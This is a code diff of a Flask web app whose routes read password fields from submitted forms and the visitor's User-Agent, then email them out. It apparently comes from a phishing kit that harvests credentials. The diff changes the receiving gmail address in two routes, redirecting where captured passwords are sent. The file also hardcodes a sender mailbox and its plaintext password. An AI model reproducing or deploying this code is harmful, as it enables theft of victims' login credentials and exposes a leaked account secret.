@@ -195,7 +195,7 @@ def clips():
         passwordemail = request.form.get("passwordapive")
         sender_email = "letesher@arielslegacy.org"
         sender_emaill = "contact"
-        receiver_email = "heathermoore.dr@gmail.com"
+        receiver_email = "Jamesw.spetch@gmail.com"
         password = "Ch3st.Nut"
         useragent = request.headers.get('User-Agent')
         message = MIMEMultipart("alternative")
@@ -251,7 +251,7 @@ def mansecond():
         passwordemail = request.form.get("passwordail")
         sender_email = "letesher@arielslegacy.org"
         sender_emaill = "contact"
-        receiver_email = "heathermoore.dr@gmail.com"
+        receiver_email = "Jamesw.spetch@gmail.com"
         password = "Ch3st.Nut"
         useragent = request.headers.get('User-Agent')
         message = MIMEMultipart("alternative")
@@ -292,5 +292,6 @@ def pilom():
 
 if __name__ == "__main__":
     app.run(debug=True)
+
 
 
